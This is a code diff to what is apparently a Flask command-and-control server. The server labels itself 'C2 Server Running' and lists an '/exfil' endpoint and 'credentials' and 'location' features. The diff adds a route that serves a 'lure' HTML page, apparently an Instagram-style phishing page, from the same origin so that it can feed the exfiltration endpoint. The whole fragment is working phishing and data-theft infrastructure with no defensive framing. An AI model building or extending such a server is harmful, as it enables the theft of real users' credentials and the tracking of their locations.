@@ -61,6 +61,15 @@ def add_cors(response):
     return response
 
 # ============================================================
+# PAGE ROUTE — serves the lure HTML from the same origin
+# ============================================================
+@app.route('/page', methods=['GET'])
+def page():
+    path = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'index_insta_version.html')
+    with open(path, 'r', encoding='utf-8') as f:
+        return f.read(), 200, {'Content-Type': 'text/html'}
+
+# ============================================================
 # MAIN ROUTE
 # ============================================================
 @app.route('/exfil', methods=['GET', 'POST', 'OPTIONS'])
@@ -176,7 +185,7 @@ def home():
     return jsonify({
         "status": "C2 Server Running",
         "version": "4.2",
-        "endpoints": ["/ping", "/exfil"],
+        "endpoints": ["/ping", "/exfil", "/page"],
         "features": ["credentials", "location"]
     }), 200
 
